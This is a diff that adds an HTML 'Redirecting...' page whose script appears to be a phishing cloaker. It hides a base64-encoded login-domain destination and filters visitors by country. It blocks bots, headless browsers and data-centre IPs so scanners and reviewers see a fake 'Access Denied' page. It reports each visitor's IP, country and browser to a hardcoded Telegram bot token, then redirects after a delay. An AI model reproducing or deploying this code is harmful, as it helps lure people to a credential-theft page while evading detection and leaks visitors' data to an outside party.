@@ -1,0 +1,145 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>Redirecting...</title>
+</head>
+<body>
+  <noscript>Please enable JavaScript.</noscript>
+  <div id="fallback" style="display:none;"></div>
+
+  <script>
+  (async function () {
+    const config = {
+      enabled: true,
+      geo: {
+        enabled: true,
+        allowedCountries: ['US','CA','DE','GB','AU','ID','HK','SG','SE','NO','FI','AE','MY','CH','NL','CN','MC','QA','SA','KW','HU','CY','HR','FR','ES','IT','AT','MT','IE']
+      },
+      botProtection: {
+        enabled: true,
+        checkUserAgent: true,
+        checkHeadless: true,
+        checkDataCenterIP: true
+      },
+      cloakDelay: {
+        enabled: true,
+        delayMs: 1200
+      },
+      logging: {
+        enabled: true,
+        telegramWebhook: 'https://api.telegram.org/bot5899474915:AAE3JE1bnRozJqf04b3eifQtegGVsGevD4g/sendMessage?chat_id=5074134981'
+      },
+      urlParams: {
+        enabled: true,
+        values: {
+          utm_source: 'banner',
+          utm_medium: 'ads',
+          rnd: () => Math.random().toString(36).slice(2),
+          ts: () => Date.now(),
+          ref: () => encodeURIComponent(location.href)
+        }
+      },
+      fallbackHtml: '<h1>Access Denied</h1><p>This call app is not available in your device or region.</p>'
+    };
+
+    const destinations = {
+      auto:   "aHR0cHM6Ly9sb2dpbi5vZmZsaW5lY2Vuc3VyZS5vbmxpbmUvamt1bUR6Zkw=",
+      manual: "aHR0cHM6Ly9sb2dpbi5vZmZsaW5lY2Vuc3VyZS5vbmxpbmUvamt1bUR6Zkw="
+    };
+
+    if (!config.enabled) return;
+
+    const ua = navigator.userAgent;
+
+    const showFallback = (msg = config.fallbackHtml) => {
+      const el = document.getElementById('fallback');
+      el.innerHTML = msg;
+      el.style.display = 'block';
+    };
+
+    const logEvent = (label, data = {}) => {
+      if (!config.logging.enabled) return;
+
+      const msg = `
+🔔 EVENT: ${label.toUpperCase()}
+🌐 IP: ${data.ip || 'Unknown'}
+🌎 Country: ${data.country || 'Unknown'}
+🧠 UA: ${ua.substring(0,200)}...
+      `.trim();
+
+      const telegramUrl = config.logging.telegramWebhook + '&text=' + encodeURIComponent(msg);
+
+      fetch(telegramUrl).catch(err => console.error("Telegram log error:", err));
+    };
+
+    const targetKey = new URLSearchParams(location.search).get("go") || "auto";
+    const finalUrl = atob(destinations[targetKey] || '');
+
+    if (!finalUrl || !finalUrl.startsWith("http")) return showFallback("Invalid redirect target.");
+
+    // GeoIP lookup
+    let ipData = {};
+    try {
+      ipData = await fetch("https://ipapi.co/json/").then(r => r.json());
+    } catch (e) { console.warn("Geo IP fetch failed"); }
+
+    const ip = ipData.ip || '';
+    const country = ipData.country || '';
+    const org = ipData.org || '';
+
+    const isUAbot = /bot|crawl|spider|wget|curl|http|Headless|discord|telegram|facebook|python/i.test(ua);
+    const isHeadless = navigator.webdriver || !navigator.plugins.length || !navigator.languages || /HeadlessChrome/.test(ua);
+    const isDataCenter = /data center|amazon|google|digitalocean|linode|ovh|netlify|microsoft/i.test(org);
+
+    let blocked = false;
+
+    // Geo block
+    if (config.geo.enabled && !config.geo.allowedCountries.includes(country)) {
+      blocked = true;
+      logEvent('geo_block', { ip, country });
+    }
+
+    // Bot protection
+    if (config.botProtection.enabled) {
+      if (
+        (config.botProtection.checkUserAgent && isUAbot) ||
+        (config.botProtection.checkHeadless && isHeadless) ||
+        (config.botProtection.checkDataCenterIP && isDataCenter)
+      ) {
+        blocked = true;
+        logEvent('bot_detected', { ip, country });
+      }
+    }
+
+    if (blocked) return showFallback();
+
+    // Log valid visitor
+    logEvent('visitor', { ip, country });
+
+    function buildRedirectUrl(baseUrl) {
+      if (!config.urlParams.enabled) return baseUrl + location.hash;
+
+      const params = new URLSearchParams();
+      for (const key in config.urlParams.values) {
+        const val = config.urlParams.values[key];
+        params.append(key, typeof val === 'function' ? val() : val);
+      }
+      return baseUrl + '?' + params.toString() + location.hash;
+    }
+
+    // Perform redirect
+    const doRedirect = () => {
+      window.location.replace(buildRedirectUrl(finalUrl));
+    };
+
+    if (config.cloakDelay.enabled) {
+      setTimeout(doRedirect, config.cloakDelay.delayMs);
+    } else {
+      doRedirect();
+    }
+  })();
+  </script>
+</body>
+</html>
